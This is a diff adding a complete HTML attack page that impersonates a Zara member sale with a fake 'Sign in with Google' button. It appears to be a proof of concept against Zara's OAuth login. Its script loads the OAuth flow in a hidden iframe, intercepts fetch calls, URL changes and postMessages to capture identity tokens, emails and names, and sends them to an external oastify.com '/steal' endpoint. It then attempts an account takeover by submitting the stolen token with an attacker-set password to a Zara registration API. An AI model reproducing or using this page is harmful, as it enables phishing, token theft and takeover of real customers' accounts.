@@ -1,0 +1,225 @@
+<!-- evil-zara.html – Host this on your server -->
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Zara Exclusive Member Sale</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #000, #333);
+            color: white;
+            text-align: center;
+            padding: 50px;
+        }
+        .container {
+            max-width: 600px;
+            margin: 0 auto;
+            background: rgba(255,255,255,0.1);
+            padding: 40px;
+            border-radius: 10px;
+            border: 1px solid #gold;
+        }
+        .google-btn {
+            background: white;
+            color: black;
+            padding: 15px 30px;
+            border: none;
+            border-radius: 5px;
+            font-size: 18px;
+            cursor: pointer;
+            margin: 20px;
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .google-btn:hover {
+            background: #f0f0f0;
+        }
+        #log {
+            background: #1a1a1a;
+            color: #00ff00;
+            font-family: monospace;
+            padding: 20px;
+            text-align: left;
+            height: 200px;
+            overflow: auto;
+            margin-top: 30px;
+            border-radius: 5px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎉 ZARA EXCLUSIVE MEMBER SALE 🎉</h1>
+        <p>50% OFF for Google Members – Limited Time!</p>
+        <button class="google-btn" onclick="startOAuth()">
+            <img src="https://www.google.com/favicon.ico" width="20">
+            Sign in with Google
+        </button>
+        
+        <div id="log">[System] Waiting for victim...</div>
+    </div>
+
+    <script>
+    // ============================================
+    // REAL ATTACK CODE – Captures Zara Identity Token
+    // ============================================
+    
+    const ATTACKER_SERVER = 'https://axbtz5tmnzvzn33b2gq8lnpybphg5c70w.oastify.com'; // Replace with your OAStify
+    
+    function log(message, data = null) {
+        const logDiv = document.getElementById('log');
+        logDiv.innerHTML += `<br>[${new Date().toLocaleTimeString()}] ${message}`;
+        if (data) logDiv.innerHTML += `<br>${JSON.stringify(data, null, 2)}`;
+    }
+    
+    // Track all iframes for token capture
+    const capturedTokens = [];
+    
+    function monitorIframeForToken(iframe) {
+        try {
+            // Method 1: Check iframe URL directly (might be blocked by CORS)
+            const iframeUrl = iframe.contentWindow.location.href;
+            checkUrlForToken(iframeUrl, 'iframe_direct');
+        } catch (e) {
+            // Method 2: Monitor for redirects by checking src attribute
+            const observer = new MutationObserver(() => {
+                const currentSrc = iframe.src;
+                if (currentSrc && currentSrc.includes('identity_token')) {
+                    const token = currentSrc.match(/identity_token=([^&]+)/)?.[1];
+                    const email = currentSrc.match(/ext_email=([^&]+)/)?.[1];
+                    
+                    if (token) {
+                        log('🔥 TOKEN CAPTURED via iframe src!', { token, email });
+                        sendToAttacker({ token, email, source: 'iframe_src' });
+                    }
+                }
+            });
+            
+            observer.observe(iframe, { attributes: true, attributeFilter: ['src'] });
+        }
+    }
+    
+    // Method 3: Monitor all network requests
+    const originalFetch = window.fetch;
+    window.fetch = function(...args) {
+        const url = args[0];
+        if (typeof url === 'string' && url.includes('identity_token')) {
+            log('🔥 TOKEN IN FETCH REQUEST!', { url });
+            sendToAttacker({ url, source: 'fetch' });
+        }
+        return originalFetch.apply(this, args);
+    };
+    
+    // Method 4: Monitor URL changes (for redirects)
+    let lastUrl = location.href;
+    setInterval(() => {
+        if (location.href !== lastUrl) {
+            checkUrlForToken(location.href, 'page_url');
+            lastUrl = location.href;
+        }
+    }, 100);
+    
+    function checkUrlForToken(url, source) {
+        if (url.includes('identity_token')) {
+            const token = url.match(/identity_token=([^&]+)/)?.[1];
+            const email = url.match(/ext_email=([^&]+)/)?.[1];
+            const name = url.match(/ext_first_name=([^&]+)/)?.[1];
+            
+            log('🔥 TOKEN FOUND IN URL!', { 
+                token, 
+                email: decodeURIComponent(email || ''),
+                name: decodeURIComponent(name || ''),
+                source 
+            });
+            
+            sendToAttacker({ token, email, name, source, fullUrl: url });
+        }
+    }
+    
+    // Method 5: Monitor postMessages
+    window.addEventListener('message', (event) => {
+        if (event.data && typeof event.data === 'string' && event.data.includes('token')) {
+            log('📨 Token in postMessage!', { origin: event.origin, data: event.data });
+            sendToAttacker({ type: 'postmessage', data: event.data, origin: event.origin });
+        }
+    }, true);
+    
+    // Send to attacker's server
+    function sendToAttacker(data) {
+        capturedTokens.push(data);
+        
+        // Send to OAStify
+        fetch(`${ATTACKER_SERVER}/steal?data=${btoa(JSON.stringify(data))}`, {
+            mode: 'no-cors'
+        });
+        
+        // Also log locally
+        log('📤 EXFILTRATED TO ATTACKER!', data);
+        
+        // If we have a token, demonstrate account takeover
+        if (data.token) {
+            demonstrateAccountTakeover(data.token, data.email);
+        }
+    }
+    
+    // DEMONSTRATE ACCOUNT TAKEOVER
+    function demonstrateAccountTakeover(token, email) {
+        log('🔄 ATTEMPTING ACCOUNT TAKEOVER with stolen token...');
+        
+        // This is what attacker would do – complete registration with their password
+        const takeoverData = {
+            identity_token: token,
+            store_id: '22701',
+            password: 'AttackerSetPassword123!',
+            accept_terms: true,
+            attacker_note: 'Account compromised via stolen identity token'
+        };
+        
+        log('⚠️ If Zara accepts this, account is TAKEN OVER!', takeoverData);
+        
+        // Try to actually do it (this will likely fail – but shows intent)
+        fetch('https://account.zara.com/api/social/complete-registration', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(takeoverData)
+        })
+        .then(r => r.text())
+        .then(result => {
+            log('🔍 Registration attempt result:', result);
+            if (result.includes('success') || result.includes('session')) {
+                log('🚨 CRITICAL: Account takeover SUCCESSFUL!');
+            }
+        })
+        .catch(e => log('❌ Registration endpoint not directly accessible', e.message));
+    }
+    
+    // Start the attack
+    function startOAuth() {
+        log('🚀 Attack initiated – loading Zara OAuth in hidden iframe...');
+        
+        // Create hidden iframe with Zara OAuth
+        const iframe = document.createElement('iframe');
+        iframe.style.display = 'none';
+        iframe.src = 'https://account.zara.com/api/oauth2/authorization/google?store_id=22701&tenant=za';
+        
+        iframe.onload = () => {
+            log('✅ Zara OAuth page loaded – victim sees Google login');
+            monitorIframeForToken(iframe);
+        };
+        
+        document.body.appendChild(iframe);
+        
+        // Also open in new window for victim to interact
+        setTimeout(() => {
+            window.open('https://account.zara.com/api/oauth2/authorization/google?store_id=22701&tenant=za', '_blank');
+        }, 1000);
+    }
+    
+    // Auto-run when page loads
+    window.onload = () => {
+        log('🎯 Attack page ready – waiting for victim to click button');
+    };
+    </script>
+</body>
+</html>
